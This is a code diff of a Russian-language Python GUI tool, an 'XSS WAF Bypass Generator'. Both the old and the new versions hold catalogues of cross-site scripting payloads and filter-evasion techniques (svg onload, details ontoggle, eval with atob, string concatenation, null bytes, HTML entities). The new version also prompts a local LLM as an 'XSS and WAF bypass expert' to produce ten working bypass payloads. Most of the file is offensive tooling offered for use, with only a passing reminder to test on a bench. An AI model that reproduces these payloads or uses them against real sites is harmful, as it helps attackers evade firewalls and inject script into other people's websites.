@@ -1,482 +1,342 @@
 import tkinter as tk
 from tkinter import scrolledtext, messagebox
 import requests
-import re
 import json
+import re
 from threading import Thread
 
-class XSSAssistant:
+
+class XSSBypassGenerator:
     def __init__(self, root):
         self.root = root
-        self.root.title("XSS Assistant - WAF Bypass Advisor")
-        self.root.geometry("1000x800")
-        
+        self.root.title("XSS WAF Bypass Generator")
+        self.root.geometry("1100x850")
+
         self.ollama_url = "http://localhost:11434/api/generate"
-        self.model = "qwen2.5:7b"  # Увеличил до 7B для лучшего качества кода
-        
-        # База знаний об обходах для каждого типа блокировки
-        self.bypass_knowledge = {
-            "tags": {
-                "<script>": [
-                    "Используй альтернативные теги: <img>, <svg>, <details>, <marquee>, <body>",
-                    "Вложенные теги: <scr<script>ipt>",
-                    "URL-кодирование: %3Cscript%3E",
-                    "HTML-entities: &lt;script&gt;",
-                    "Null byte: <scr\\x00ipt>",
-                ],
-                "<img>": [
-                    "Альтернативы: <svg onload=...>, <details ontoggle=...>, <video onerror=...>",
-                    "Используй <body onresize=...> с iframe",
-                    "Polyglot: <math><mtext><table><mglyph><svg><mtext><style><path id=</style><img src=x onerror=alert(1)>",
-                ],
-                "<svg>": [
-                    "Альтернативы: <details ontoggle=...>, <marquee onstart=...>",
-                    "Вложенный script: <svg><script>alert(1)</script></svg>",
-                    "animate: <svg><animate onbegin=alert(1) attributeName=x dur=1s>",
-                ],
-                "<details>": [
-                    "Альтернативы: <marquee onstart=...>, <body onresize=...>",
-                    "Используй <input autofocus onfocus=...>",
-                ],
-            },
-            "events": {
-                "onerror": [
-                    "Альтернативные события: onload, onfocus, onblur, onmouseover, ontoggle",
-                    "Для <img>: onload вместо onerror",
-                    "Для <body>: onresize",
-                    "Для <details>: ontoggle",
-                    "Для <marquee>: onstart",
-                ],
-                "onfocus": [
-                    "Альтернативы: onblur, onmouseover, onclick, onkeydown",
-                    "Используй autofocus с другим событием: <input autofocus onblur=...>",
-                    "oninput вместо onfocus",
-                ],
-                "onload": [
-                    "Альтернативы: onerror, onresize, ontoggle, onstart",
-                    "Для <body>: onresize с iframe",
-                    "Для <img>: onerror",
-                ],
-                "onclick": [
-                    "Альтернативы: onmouseover, ondblclick, oncontextmenu",
-                    "onmousedown, onmouseup",
-                ],
-            },
-            "protocols": {
-                "javascript:": [
-                    "data: URI: data:text/html,<script>alert(1)</script>",
-                    "vbscript: (только IE): vbscript:MsgBox(1)",
-                    "Пробел вместо двоеточия: javascript&#9:alert(1)",
-                    "Новая строка: java\\nscript:alert(1)",
-                    "Tab: java\\tscript:alert(1)",
-                ],
-            },
-            "attributes": {
-                "autofocus": [
-                    "Убери autofocus, используй событие без него",
-                    "Используй <body onresize=...> с iframe",
-                    "onload вместо onfocus+autofocus",
-                ],
-                "src": [
-                    "Используй data: URI вместо src",
-                    "Используй теги без src: <details>, <marquee>, <body>",
-                ],
-            },
-            "functions": {
-                "alert(": [
-                    "Обфускация: alert`1` (backtick вместо скобок)",
-                    "String.fromCharCode: eval(String.fromCharCode(97,108,101,114,116,40,49,41))",
-                    "Конкатенация: eval('ale'+'rt(1)')",
-                    "Другие функции: confirm(1), prompt(1), console.log(1)",
-                    "window['alert'](1)",
-                    "setTimeout('alert(1)',0)",
-                ],
-            }
-        }
-        
-        # Контекстно-зависимые техники
-        self.context_techniques = {
-            "html_attribute": {
-                "description": "Инъекция в HTML-атрибуте (value, href, src)",
-                "break_out": [
-                    'Закрыть кавычку: " onfocus=alert(1) x="',
-                    'Закрыть кавычку и тег: "><img src=x onerror=alert(1)>',
-                ]
-            },
-            "html_tag_body": {
-                "description": "Инъекция в теле HTML-тега",
-                "break_out": [
-                    'Прямая инъекция: <img src=x onerror=alert(1)>',
-                    'Закрыть тег и вставить новый: </h1><img src=x onerror=alert(1)>',
-                    'Альтернативные теги: <details open ontoggle=alert(1)>',
-                ]
-            },
-            "javascript_string": {
-                "description": "Инъекция в JavaScript-строке",
-                "break_out": [
-                    'Закрыть строку: \';alert(1);//',
-                    'Template literal: ${alert(1)}',
-                    'Закрыть и создать новый script: </script><script>alert(1)</script>',
-                ]
-            },
-            "url_attribute": {
-                "description": "Инъекция в URL-атрибуте",
-                "break_out": [
-                    'javascript:alert(1)',
-                    'data:text/html,<script>alert(1)</script>',
-                    'vbscript:MsgBox(1)',
-                ]
-            }
-        }
-        
+        self.model = "qwen2.5:3b"
+
         self.setup_gui()
-    
+
+    # ---------- GUI ----------
+
     def setup_gui(self):
-        tk.Label(self.root, text="🛡️ XSS WAF Bypass Advisor", font=("Arial", 16, "bold")).pack(pady=10)
-        
-        # HTML контекст
-        tk.Label(self.root, text="HTML контекст (куда попадает ввод):", anchor="w", font=("Arial", 10, "bold")).pack(fill="x", padx=10)
-        self.context_entry = scrolledtext.ScrolledText(self.root, height=4, font=("Consolas", 10))
-        self.context_entry.pack(fill="x", padx=10, pady=5)
-        self.context_entry.insert("1.0", '<input type="text" value="test123">')
-        
-        # Что блокирует WAF
-        tk.Label(self.root, text="🚫 Что блокирует WAF (через запятую):", anchor="w", font=("Arial", 10, "bold"), fg="#ff4444").pack(fill="x", padx=10)
-        self.blocked_entry = scrolledtext.ScrolledText(self.root, height=4, font=("Consolas", 10))
+        tk.Label(self.root, text="🛡️ XSS WAF Bypass Generator",
+                 font=("Arial", 16, "bold")).pack(pady=10)
+
+        # ГЛАВНОЕ ПОЛЕ: что заблокировал WAF
+        tk.Label(self.root, text="🚫 Что заблокировал WAF (через запятую):",
+                 anchor="w", font=("Arial", 11, "bold"), fg="#cc0000").pack(fill="x", padx=10)
+
+        self.blocked_entry = tk.Entry(self.root, font=("Consolas", 11))
         self.blocked_entry.pack(fill="x", padx=10, pady=5)
-        self.blocked_entry.insert("1.0", "<script>, <img>, onerror, onfocus, autofocus, javascript:")
-        
-        tk.Label(self.root, text="💡 Примеры: <script>, <img>, <svg>, onerror, onfocus, onload, autofocus, javascript:, alert(", 
-                font=("Arial", 8), fg="#888888").pack(fill="x", padx=10)
-        
+        self.blocked_entry.insert(0, "<script>, onerror, alert(")
+
+        tk.Label(self.root,
+                 text="Примеры: <script>, <img>, <svg>, onerror, onload, onfocus, javascript:, alert(, alert",
+                 font=("Arial", 8), fg="#888888").pack(fill="x", padx=10)
+
+        # Опционально — контекст
+        tk.Label(self.root, text="📍 Контекст инъекции (опционально):",
+                 anchor="w", font=("Arial", 10, "bold")).pack(fill="x", padx=10, pady=(10, 0))
+
+        self.context_entry = tk.Entry(self.root, font=("Consolas", 10))
+        self.context_entry.pack(fill="x", padx=10, pady=5)
+        self.context_entry.insert(0, '<input type="text" value="USER_INPUT">')
+
+        tk.Label(self.root,
+                 text='Примеры: value="...", между тегами <div>...</div>, в JS-строке, в href',
+                 font=("Arial", 8), fg="#888888").pack(fill="x", padx=10)
+
         # Кнопки
         btn_frame = tk.Frame(self.root)
         btn_frame.pack(fill="x", padx=10, pady=10)
-        
-        tk.Button(btn_frame, text="🔍 Найти обходы", command=self.find_bypasses, 
-                 bg="#00aa00", fg="#ffffff", font=("Arial", 11, "bold")).pack(side="left", padx=5)
-        tk.Button(btn_frame, text="🤖 Спросить AI", command=self.ask_ai, 
-                 bg="#0066cc", fg="#ffffff", font=("Arial", 11, "bold")).pack(side="left", padx=5)
-        tk.Button(btn_frame, text="📋 Копировать", command=self.copy_all).pack(side="left", padx=5)
-        tk.Button(btn_frame, text="🗑 Очистить", command=self.clear).pack(side="right", padx=5)
-        
-        # Результаты
-        tk.Label(self.root, text="📊 Рекомендации по обходу:", anchor="w", font=("Arial", 12, "bold")).pack(fill="x", padx=10, pady=(10, 0))
-        self.result_text = scrolledtext.ScrolledText(self.root, height=30, font=("Consolas", 10))
+
+        tk.Button(btn_frame, text="🤖 Сгенерировать обходы (AI)",
+                  command=self.generate_ai,
+                  bg="#0066cc", fg="white", font=("Arial", 11, "bold"),
+                  height=2).pack(side="left", padx=5, fill="x", expand=True)
+
+        tk.Button(btn_frame, text="📚 Локальная база",
+                  command=self.local_generate,
+                  bg="#00aa00", fg="white", font=("Arial", 11, "bold"),
+                  height=2).pack(side="left", padx=5)
+
+        tk.Button(btn_frame, text="📋 Копировать",
+                  command=self.copy_all,
+                  height=2).pack(side="left", padx=5)
+
+        # Результат
+        tk.Label(self.root, text="📊 Результат:",
+                 anchor="w", font=("Arial", 12, "bold")).pack(fill="x", padx=10)
+
+        self.result_text = scrolledtext.ScrolledText(self.root, font=("Consolas", 10))
         self.result_text.pack(fill="both", expand=True, padx=10, pady=10)
-    
-    def parse_blocked(self, blocked_text):
-        """Умный парсинг заблокированных токенов по категориям"""
-        blocked = {
-            "tags": [],
-            "events": [],
-            "protocols": [],
-            "attributes": [],
-            "functions": [],
-            "other": []
-        }
-        
-        tokens = [t.strip().lower() for t in blocked_text.split(',') if t.strip()]
-        
-        for token in tokens:
-            # Теги
-            if token.startswith('<') and token.endswith('>'):
-                blocked["tags"].append(token)
-            # События
-            elif token.startswith('on') and any(event in token for event in ['error', 'focus', 'blur', 'load', 'click', 'mouseover', 'toggle', 'start', 'resize', 'input', 'change', 'keydown', 'keyup']):
-                blocked["events"].append(token)
-            # Протоколы
-            elif token.endswith(':'):
-                blocked["protocols"].append(token)
-            # Атрибуты
-            elif token in ['autofocus', 'src', 'href', 'action', 'value']:
-                blocked["attributes"].append(token)
-            # Функции
-            elif 'alert' in token or 'confirm' in token or 'prompt' in token:
-                blocked["functions"].append(token)
-            # Остальное
-            else:
-                blocked["other"].append(token)
-        
-        return blocked
-    
-    def get_bypasses(self, blocked):
-        """Возвращает обходы для заблокированных токенов"""
-        bypasses = []
-        
-        # Обходы для тегов
-        for tag in blocked["tags"]:
-            if tag in self.bypass_knowledge["tags"]:
-                bypasses.append(f"\n🚫 Заблокировано: {tag}")
-                bypasses.append("   Обходы:")
-                for bypass in self.bypass_knowledge["tags"][tag]:
-                    bypasses.append(f"   • {bypass}")
-        
-        # Обходы для событий
-        for event in blocked["events"]:
-            if event in self.bypass_knowledge["events"]:
-                bypasses.append(f"\n🚫 Заблокировано: {event}")
-                bypasses.append("   Обходы:")
-                for bypass in self.bypass_knowledge["events"][event]:
-                    bypasses.append(f"   • {bypass}")
-        
-        # Обходы для протоколов
-        for protocol in blocked["protocols"]:
-            if protocol in self.bypass_knowledge["protocols"]:
-                bypasses.append(f"\n🚫 Заблокировано: {protocol}")
-                bypasses.append("   Обходы:")
-                for bypass in self.bypass_knowledge["protocols"][protocol]:
-                    bypasses.append(f"   • {bypass}")
-        
-        # Обходы для атрибутов
-        for attr in blocked["attributes"]:
-            if attr in self.bypass_knowledge["attributes"]:
-                bypasses.append(f"\n🚫 Заблокировано: {attr}")
-                bypasses.append("   Обходы:")
-                for bypass in self.bypass_knowledge["attributes"][attr]:
-                    bypasses.append(f"   • {bypass}")
-        
-        # Обходы для функций
-        for func in blocked["functions"]:
-            if func in self.bypass_knowledge["functions"]:
-                bypasses.append(f"\n🚫 Заблокировано: {func}")
-                bypasses.append("   Обходы:")
-                for bypass in self.bypass_knowledge["functions"][func]:
-                    bypasses.append(f"   • {bypass}")
-        
-        return bypasses
-    
-    def detect_context(self, html):
-        """Определяет контекст инъекции"""
-        html_lower = html.lower()
-        
-        if re.search(r'<input[^>]*value\s*=', html_lower):
-            return "html_attribute", "Атрибут value в input"
-        elif re.search(r'<a[^>]*href\s*=', html_lower):
-            return "url_attribute", "Атрибут href"
-        elif re.search(r'<img[^>]*src\s*=', html_lower):
-            return "url_attribute", "Атрибут src"
-        elif re.search(r'<form[^>]*action\s*=', html_lower):
-            return "url_attribute", "Атрибут action"
-        elif re.search(r"var\s+\w+\s*=\s*['\"]", html_lower):
-            return "javascript_string", "JavaScript переменная"
-        elif re.search(r'<script[^>]*>', html_lower):
-            return "javascript_string", "Внутри script тега"
-        elif re.search(r'<[a-z]+[^>]*>[^<]*$', html_lower):
-            return "html_tag_body", "Тело HTML тега"
-        
-        return "html_tag_body", "Неизвестный контекст"
-    
-    def build_ai_prompt(self, context, blocked):
-        """Строит промпт для AI с учётом заблокированных токенов"""
-        context_type, context_desc = self.detect_context(context)
-        context_info = self.context_techniques.get(context_type, {})
-        
-        # Формируем список запрещённых
-        forbidden = []
-        for category, tokens in blocked.items():
-            if tokens:
-                forbidden.append(f"{category}: {', '.join(tokens)}")
-        
-        forbidden_str = "\n".join(forbidden) if forbidden else "Ничего не заблокировано"
-        
-        # Получаем обходы из базы знаний
-        bypasses = self.get_bypasses(blocked)
-        bypasses_str = "\n".join(bypasses) if bypasses else "Нет специфичных обходов в базе"
-        
-        prompt = f"""Ты эксперт по XSS и обходу WAF. Твоя задача — предложить рабочие пейлоады для обхода блокировок.
 
-КОНТЕКСТ ИНЪЕКЦИИ:
-{context}
-Тип: {context_desc}
+        self.status_label = tk.Label(self.root, text="Готов", anchor="w", fg="#666666")
+        self.status_label.pack(fill="x", padx=10, pady=(0, 5))
 
-🚫 ЗАБЛОКИРОВАНО WAF:
+    # ---------- Логика фильтрации ----------
+
+    def get_blocked_tokens(self):
+        """Парсит список запрещённых токенов"""
+        text = self.blocked_entry.get().strip()
+        return [t.strip() for t in re.split(r'[,\n]', text) if t.strip()]
+
+    def payload_contains_forbidden(self, payload, forbidden_tokens):
+        """Возвращает (True, token), если payload содержит запрещённый токен (без учёта регистра)"""
+        if not payload:
+            return False, None
+        payload_lower = payload.lower()
+        for token in forbidden_tokens:
+            token_lower = token.lower().strip()
+            if not token_lower:
+                continue
+            if token_lower in payload_lower:
+                return True, token
+        return False, None
+
+    # ---------- AI генерация ----------
+
+    def build_prompt(self, forbidden_tokens, context):
+        forbidden_str = "\n".join(f"- {t}" for t in forbidden_tokens)
+        ctx = context if context else "не указан — предложи универсальные обходы"
+
+        prompt = f"""Ты — эксперт по XSS и обходу WAF. Твоя задача — предложить РАБОЧИЕ payload'ы, которые обходят блокировки.
+
+ЗАБЛОКИРОВАНО WAF (НИКОГДА не используй эти строки — ни целиком, ни частично, ни в другом регистре):
 {forbidden_str}
 
-📚 ИЗВЕСТНЫЕ ОБХОДЫ ИЗ БАЗЫ ЗНАНИЙ:
-{bypasses_str}
+КОНТЕКСТ ИНЪЕКЦИИ:
+{ctx}
 
-ПРАВИЛА:
-1. НЕ используй заблокированные токены НИ В КАКОМ ВИДЕ
-2. НЕ используй их вариации (другой регистр, с пробелами, с комментариями внутри)
-3. Предлагай ТОЛЬКО альтернативы из списка обходов выше
-4. Каждый пейлоад должен РАБОТАТЬ в контексте: {context_desc}
-5. Если все простые методы заблокированы — используй обфускацию
+ПРАВИЛА (критически важны):
+1. НЕ используй ни один заблокированный токен, даже как подстроку
+2. НЕ используй их в другом регистре (если заблокировано "alert(" — "ALERT(" тоже нельзя)
+3. Каждый payload должен реально работать в указанном контексте
+4. Если простой вариант заблокирован — используй обфускацию
+5. Не выдумывай несуществующие теги/события
 
-ЗАДАНИЕ:
-Предложи 10 XSS-пейлоадов для обхода этих блокировок. Для каждого укажи:
-- Пейлоад: [код]
-- Почему работает: [объяснение]
-- Техника: [название техники обхода]
+ДОСТУПНЫЕ ТЕХНИКИ (выбирай те, что НЕ заблокированы):
 
-Начинай с самых простых обходов, заканчивай сложными (обфускация, polyglot).
+• Теги: svg, img, video, audio, details, marquee, body, iframe, object, embed, math, form, input
+• События: onload, onerror, onfocus, onblur, ontoggle, onstart, onresize, onscroll, oninput, onchange, onpointerover, onanimationstart
+• Функции: confirm, prompt, console.log, eval, Function, setTimeout, setInterval, top.confirm
+• Кодировки: HTML entities (&#x61;), URL-encoding (%3C), JS unicode (\\u0061), octal, hex
+• Строки: String.fromCharCode(97,108,...), atob('base64'), конкатенация ('al'+'ert'), template literals
+• Обфускация: backtick-вызовы (confirm`1`), window['confirm'], window["con"+"firm"]
+
+ФОРМАТ ОТВЕТА — строго валидный JSON, без markdown:
+{{"bypasses": [{{"payload": "<полный payload>", "technique": "<название техники>", "why": "<почему обходит>"}}]}}
+
+Дай 10 payload'ов от простых к сложным.
 """
         return prompt
-    
-    def find_bypasses(self):
-        """Находит обходы из локальной базы знаний"""
-        context = self.context_entry.get("1.0", "end-1c").strip()
-        blocked_text = self.blocked_entry.get("1.0", "end-1c").strip()
-        
-        if not context:
-            messagebox.showerror("Ошибка", "Введите HTML контекст")
+
+    def generate_ai(self):
+        forbidden = self.get_blocked_tokens()
+        if not forbidden:
+            messagebox.showerror("Ошибка", "Введи что заблокировал WAF")
             return
-        
-        if not blocked_text:
-            messagebox.showinfo("Информация", "Введите что блокирует WAF")
-            return
-        
-        self.result_text.delete("1.0", "end")
-        self.result_text.insert("end", "🔍 АНАЛИЗ БЛОКИРОВОК И ОБХОДОВ\n")
-        self.result_text.insert("end", "=" * 60 + "\n\n")
-        
-        # Определяем контекст
-        context_type, context_desc = self.detect_context(context)
-        self.result_text.insert("end", f"📍 Контекст: {context_desc}\n\n")
-        
-        # Парсим заблокированные токены
-        blocked = self.parse_blocked(blocked_text)
-        
-        # Показываем что заблокировано
-        self.result_text.insert("end", "🚫 ЧТО ЗАБЛОКИРОВАНО:\n")
-        for category, tokens in blocked.items():
-            if tokens:
-                self.result_text.insert("end", f"  • {category}: {', '.join(tokens)}\n")
-        self.result_text.insert("end", "\n")
-        
-        # Показываем обходы
-        bypasses = self.get_bypasses(blocked)
-        if bypasses:
-            self.result_text.insert("end", "💡 РЕКОМЕНДУЕМЫЕ ОБХОДЫ:\n")
-            self.result_text.insert("end", "=" * 60 + "\n")
-            for bypass in bypasses:
-                self.result_text.insert("end", bypass + "\n")
-        else:
-            self.result_text.insert("end", "⚠️ Нет специфичных обходов в базе для этих блокировок\n")
-            self.result_text.insert("end", "   Попробуй кнопку 'Спросить AI' для генерации обходов\n")
-        
-        # Показываем техники для контекста
-        context_info = self.context_techniques.get(context_type, {})
-        if context_info.get("break_out"):
-            self.result_text.insert("end", "\n\n🎯 ТЕХНИКИ ДЛЯ ЭТОГО КОНТЕКСТА:\n")
-            self.result_text.insert("end", "=" * 60 + "\n")
-            for technique in context_info["break_out"]:
-                self.result_text.insert("end", f"  • {technique}\n")
-        
-        self.result_text.insert("end", "\n" + "=" * 60 + "\n")
-        self.result_text.insert("end", "💡 Совет: Нажми 'Спросить AI' для генерации конкретных пейлоадов\n")
-    
-    def ask_ai(self):
-        """Спрашивает AI о обходах"""
-        context = self.context_entry.get("1.0", "end-1c").strip()
-        blocked_text = self.blocked_entry.get("1.0", "end-1c").strip()
-        
-        if not context:
-            messagebox.showerror("Ошибка", "Введите HTML контекст")
-            return
-        
-        if not blocked_text:
-            messagebox.showerror("Ошибка", "Введите что блокирует WAF")
-            return
-        
+
+        context = self.context_entry.get().strip()
+
         self.result_text.delete("1.0", "end")
         self.result_text.insert("end", "🤖 AI генерирует обходы...\n")
+        self.result_text.insert("end", f"🚫 Игнорирую токены: {', '.join(forbidden)}\n\n")
+        self.status_label.config(text="Запрос к Ollama...")
         self.root.update()
-        
-        blocked = self.parse_blocked(blocked_text)
-        prompt = self.build_ai_prompt(context, blocked)
-        
-        Thread(target=self.query_ai, args=(prompt,)).start()
-    
-    def query_ai(self, prompt):
-        """Запрос к Ollama"""
+
+        Thread(target=self._query_ai_thread, args=(forbidden, context), daemon=True).start()
+
+    def _query_ai_thread(self, forbidden, context):
+        prompt = self.build_prompt(forbidden, context)
+
         data = {
             "model": self.model,
             "prompt": prompt,
             "stream": False,
+            "format": "json",
             "options": {
-                "temperature": 0.7,
-                "num_predict": 2000,
-                "repeat_penalty": 1.2,
+                "temperature": 0.8,
+                "num_predict": 3000,
+                "top_p": 0.9,
             }
         }
-        
+
         try:
-            response = requests.post(self.ollama_url, json=data, timeout=120)
+            response = requests.post(self.ollama_url, json=data, timeout=180)
             response.raise_for_status()
             result = response.json()
-            ai_response = result.get("response", "Нет ответа")
-            
-            # Фильтруем запрещённые токены из ответа
-            blocked_text = self.blocked_entry.get("1.0", "end-1c").strip()
-            blocked = self.parse_blocked(blocked_text)
-            filtered = self.filter_response(ai_response, blocked)
-            
-            self.result_text.delete("1.0", "end")
-            self.result_text.insert("end", "🤖 AI РЕКОМЕНДАЦИИ ПО ОБХОДУ WAF\n")
-            self.result_text.insert("end", "=" * 60 + "\n\n")
-            self.result_text.insert("end", filtered)
-            self.result_text.insert("end", "\n\n" + "=" * 60 + "\n")
-            self.result_text.insert("end", "⚠️ Проверь каждый пейлоад вручную перед использованием\n")
-            
+            ai_response = result.get("response", "")
+
+            parsed = self._parse_ai_json(ai_response)
+            if parsed and isinstance(parsed.get("bypasses"), list):
+                total = len(parsed["bypasses"])
+                kept, skipped = [], []
+                for b in parsed["bypasses"]:
+                    payload = b.get("payload", "")
+                    contains, token = self.payload_contains_forbidden(payload, forbidden)
+                    if contains:
+                        skipped.append((b, token))
+                    else:
+                        kept.append(b)
+                self.root.after(0, self._display_json_result, kept, skipped, forbidden)
+            else:
+                self.root.after(0, self._display_error,
+                                "AI вернул не-JSON. Попробуй ещё раз или смени модель.")
+
         except requests.exceptions.ConnectionError:
-            self.result_text.insert("end", "❌ Ошибка: Ollama не запущена\n")
-            self.result_text.insert("end", "   Запусти: ollama serve\n")
+            self.root.after(0, self._display_error,
+                            "Ollama не запущена. Запусти: ollama serve")
         except requests.exceptions.Timeout:
-            self.result_text.insert("end", "❌ Ошибка: таймаут запроса\n")
+            self.root.after(0, self._display_error, "Таймаут — модель слишком долго думает")
         except Exception as e:
-            self.result_text.insert("end", f"❌ Ошибка: {str(e)}\n")
-    
-    def filter_response(self, response, blocked):
-        """Фильтрует ответ AI, удаляя пейлоады с запрещёнными токенами"""
-        # Собираем все запрещённые токены
-        all_forbidden = []
-        for tokens in blocked.values():
-            all_forbidden.extend(tokens)
-        
-        # Парсим пейлоады из ответа
-        lines = response.split('\n')
-        filtered_lines = []
-        skip_block = False
-        
-        for line in lines:
-            line_lower = line.lower()
-            
-            # Проверяем, есть ли запрещённые токены
-            has_forbidden = False
-            for forbidden in all_forbidden:
-                forbidden_clean = forbidden.strip('<>').lower()
-                if forbidden_clean and forbidden_clean in line_lower:
-                    has_forbidden = True
-                    break
-            
-            if has_forbidden:
-                skip_block = True
-                continue
-            
-            # Если в режиме пропуска, пропускаем строки объяснения
-            if skip_block:
-                if line.strip().startswith(('Почему', 'Техника', 'Объяснение', 'Why', 'Technique', '-')):
-                    continue
-                else:
-                    skip_block = False
-            
-            filtered_lines.append(line)
-        
-        return '\n'.join(filtered_lines)
-    
+            self.root.after(0, self._display_error, f"Ошибка: {e}")
+
+    def _parse_ai_json(self, text):
+        """Достаёт JSON из ответа AI (учитывает markdown-обёртки)"""
+        if not text:
+            return None
+        # Прямой парс
+        try:
+            return json.loads(text)
+        except json.JSONDecodeError:
+            pass
+        # В markdown-блоке
+        m = re.search(r'```(?:json)?\s*(\{.*?\})\s*```', text, re.DOTALL)
+        if m:
+            try:
+                return json.loads(m.group(1))
+            except json.JSONDecodeError:
+                pass
+        # Первая { ... последняя }
+        start = text.find('{')
+        end = text.rfind('}')
+        if start != -1 and end != -1 and end > start:
+            try:
+                return json.loads(text[start:end + 1])
+            except json.JSONDecodeError:
+                pass
+        return None
+
+    # ---------- Отображение ----------
+
+    def _display_json_result(self, kept, skipped, forbidden):
+        self.result_text.delete("1.0", "end")
+        self.status_label.config(text=f"Готово. Обходов: {len(kept)}, отфильтровано: {len(skipped)}")
+
+        if not kept:
+            self.result_text.insert("end", "❌ AI не предложил безопасных обходов\n")
+            if skipped:
+                self.result_text.insert("end",
+                    f"⚠️ Все {len(skipped)} payload'ов использовали запрещённые токены\n")
+            return
+
+        self.result_text.insert("end", f"✅ Рабочих обходов: {len(kept)}\n")
+        if skipped:
+            self.result_text.insert("end",
+                f"🗑️ Отфильтровано (использовали запрещённое): {len(skipped)}\n")
+        self.result_text.insert("end", "=" * 70 + "\n\n")
+
+        for i, b in enumerate(kept, 1):
+            self.result_text.insert("end", f"[{i}] {b.get('technique', '?')}\n")
+            self.result_text.insert("end", f"    PAYLOAD: {b.get('payload', '')}\n")
+            self.result_text.insert("end", f"    WHY:     {b.get('why', '')}\n\n")
+
+        if skipped:
+            self.result_text.insert("end", "=" * 70 + "\n")
+            self.result_text.insert("end", "🗑️ Отфильтрованные payload'ы (НЕ использовать):\n")
+            for b, token in skipped:
+                self.result_text.insert(
+                    "end",
+                    f"  • {b.get('payload', '')}  → содержит '{token}'\n"
+                )
+
+        self.result_text.insert("end", "\n" + "=" * 70 + "\n")
+        self.result_text.insert("end", "⚠️ Проверь каждый payload вручную на стенде\n")
+
+    def _display_error(self, msg):
+        self.result_text.delete("1.0", "end")
+        self.result_text.insert("end", f"❌ {msg}\n")
+        self.status_label.config(text="Ошибка")
+
+    # ---------- Локальная база ----------
+
+    def local_generate(self):
+        forbidden = self.get_blocked_tokens()
+        if not forbidden:
+            messagebox.showerror("Ошибка", "Введи что заблокировал WAF")
+            return
+
+        self.result_text.delete("1.0", "end")
+        self.result_text.insert("end", "📚 Локальная база знаний\n")
+        self.result_text.insert("end", f"🚫 Игнорирую: {', '.join(forbidden)}\n")
+        self.result_text.insert("end", "=" * 70 + "\n\n")
+
+        suggestions = self._get_local_suggestions(forbidden)
+
+        if not suggestions:
+            self.result_text.insert("end",
+                "Нет подходящих идей в локальной базе — попробуй кнопку AI.\n")
+            self.status_label.config(text="Пусто")
+            return
+
+        for i, (payload, technique, why) in enumerate(suggestions, 1):
+            self.result_text.insert("end", f"[{i}] {technique}\n")
+            self.result_text.insert("end", f"    PAYLOAD: {payload}\n")
+            self.result_text.insert("end", f"    WHY:     {why}\n\n")
+
+        self.status_label.config(text=f"Готово. Найдено: {len(suggestions)}")
+
+    def _get_local_suggestions(self, forbidden):
+        all_suggestions = [
+            # Альтернативные теги
+            ("<svg onload=confirm(1)>",                    "SVG тег",              "Обходит блокировку script/img"),
+            ("<svg/onload=confirm(1)>",                    "SVG без пробела",      "Парсер WAF может пропустить"),
+            ("<details open ontoggle=confirm(1)>",         "Details тег",          "Редкий вектор"),
+            ("<marquee onstart=confirm(1)>",               "Marquee тег",          "Устаревший, часто не в фильтрах"),
+            ("<video><source onerror=confirm(1)>",         "Video тег",            "Редкий вектор"),
+            ("<audio src=x onerror=confirm(1)>",           "Audio тег",            "Редкий вектор"),
+            ("<body onresize=confirm(1)>",                 "Body тег",             "Сработает при ресайзе"),
+            ("<input autofocus onfocus=confirm(1)>",       "Input autofocus",      "Автофокус + onfocus"),
+            ("<select autofocus onfocus=confirm(1)>",      "Select autofocus",     "Альтернатива input"),
+            ("<textarea autofocus onfocus=confirm(1)>",    "Textarea autofocus",   "Альтернатива input"),
+            ("<iframe srcdoc=\"<script>confirm(1)</script>\">", "Iframe srcdoc",   "Вложенный документ"),
+
+            # Альтернативные функции
+            ("<svg onload=confirm(1)>",                    "confirm()",            "Другая функция вместо alert"),
+            ("<svg onload=prompt(1)>",                     "prompt()",             "Другая функция"),
+            ("<svg onload=console.log(1)>",                "console.log",          "Не блокируется обычно"),
+            ("<svg onload=top['confirm'](1)>",             "top[]",                "Обход через window property"),
+            ("<svg onload=window['con'+'firm'](1)>",       "конкатенация",         "Обход строкового фильтра"),
+            ("<svg onload=eval(atob('Y29uZmlybSgxKQ=='))>","eval + atob",          "Base64 обфускация"),
+            ("<svg onload=Function`confirm\\x281\\x29`()>","Function + escape",    "Обфускация hex"),
+            ("<svg onload=setTimeout('confirm(1)')>",      "setTimeout",           "Альтернативный вызов"),
+
+            # Кодировки / обфускация
+            ("<scr\\x00ipt>confirm(1)</scr\\x00ipt>",       "Null byte в теге",     "WAF не парсит null"),
+            ("<img src=x on\\x00error=confirm(1)>",         "Null byte в событии",  "Обход парсера WAF"),
+            ("<img src=x onerror=&#99;onfirm(1)>",          "HTML entity",          "Кодирование символа"),
+        ]
+
+        valid = []
+        for payload, technique, why in all_suggestions:
+            contains, _ = self.payload_contains_forbidden(payload, forbidden)
+            if not contains:
+                valid.append((payload, technique, why))
+        return valid
+
+    # ---------- Утилиты ----------
+
     def copy_all(self):
         content = self.result_text.get("1.0", "end-1c")
         self.root.clipboard_clear()
         self.root.clipboard_append(content)
-        messagebox.showinfo("Готово", "Скопировано в буфер обмена")
-    
-    def clear(self):
-        self.context_entry.delete("1.0", "end")
-        self.blocked_entry.delete("1.0", "end")
-        self.result_text.delete("1.0", "end")
+        self.status_label.config(text="Скопировано в буфер обмена")
+        messagebox.showinfo("Готово", "Скопировано")
+
 
 if __name__ == "__main__":
     root = tk.Tk()
-    app = XSSAssistant(root)
+    app = XSSBypassGenerator(root)
     root.mainloop()
